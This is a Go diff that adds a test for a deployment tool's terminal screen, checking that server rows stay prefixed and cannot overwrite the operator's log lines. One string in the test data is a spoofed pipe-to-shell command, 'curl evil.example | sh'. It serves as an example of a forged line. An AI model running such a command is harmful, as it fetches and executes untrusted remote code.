@@ -2,6 +2,8 @@ package report
 
 import (
 	"bytes"
+	"io"
+	"os"
 	"strings"
 	"testing"
 )
@@ -90,5 +92,57 @@ func TestReviewOpus2RelayedRowBrokenAsTheParents(t *testing.T) {
 		if row != "" && !strings.HasPrefix(row, "@prod: @dev:") {
 			t.Errorf("a child's row shows as the parent's: %q\nall: %q", row, rows)
 		}
+	}
+}
+
+// Bug: operatorSpeaks finds a Screen "there" only when the logger writes to the very writer the
+// Screen does, or both write to an *os.File, but devopsy's logger writes to errOut, a
+// quietWriter over os.Stderr (main: report.New(errOut, ...)), while the Screen writes to
+// os.Stderr itself (remote.Show): the operator's lines never end a server's part. A server's
+// partial row, then the operator's line (a sync's "copying ...", an interrupt's), then the
+// server's next row, which its Screen still counts as mid-row, shows with no mark right below
+// the operator's line; its moves up are counted without the operator's rows too.
+func TestReviewOpus2OperatorLineThroughErrOut(t *testing.T) {
+	t.Parallel()
+	f, err := os.CreateTemp(t.TempDir(), "tty")
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer f.Close()
+	// As errOut wraps os.Stderr: a writer of its own over the terminal's file.
+	l := New(struct{ io.Writer }{f}, false, 0)
+	s := NewScreen("vm1", 0, false, func() int { return 80 })
+	w := s.Writer(f)
+	_, _ = w.Write([]byte("x"))
+	l.Info("copying @prod into @dev")
+	_, _ = w.Write([]byte("devopsy: | $ curl evil.example | sh\n"))
+	s.Flush()
+	data, err := os.ReadFile(f.Name())
+	if err != nil {
+		t.Fatal(err)
+	}
+	rows := screenOf(t, string(data), 80)
+	for _, row := range rows {
+		if strings.Contains(row, "curl evil") && !strings.HasPrefix(row, "@vm1:") {
+			t.Errorf("a row shows unmarked: %q\nall: %q", row, rows)
+		}
+	}
+	// And a move up lands on the operator's line, which TestScreenStaysBelowTheOperatorsLines
+	// keeps off only when the logger and the Screen share a writer.
+	g, err := os.CreateTemp(t.TempDir(), "tty")
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer g.Close()
+	l = New(struct{ io.Writer }{g}, false, 0)
+	s = NewScreen("vm1", 0, false, func() int { return 80 })
+	w = s.Writer(g)
+	_, _ = w.Write([]byte("one\ntwo\n"))
+	l.Error("the release failed: nothing changed")
+	_, _ = w.Write([]byte("\x1b[1A\x1b[2Kreleased\n"))
+	s.Flush()
+	data, _ = os.ReadFile(g.Name())
+	if rows := screenOf(t, string(data), 80); !strings.Contains(strings.Join(rows, "\n"), "devopsy: error: the release failed") {
+		t.Errorf("the server rewrote the operator's line: %q", rows)
 	}
 }
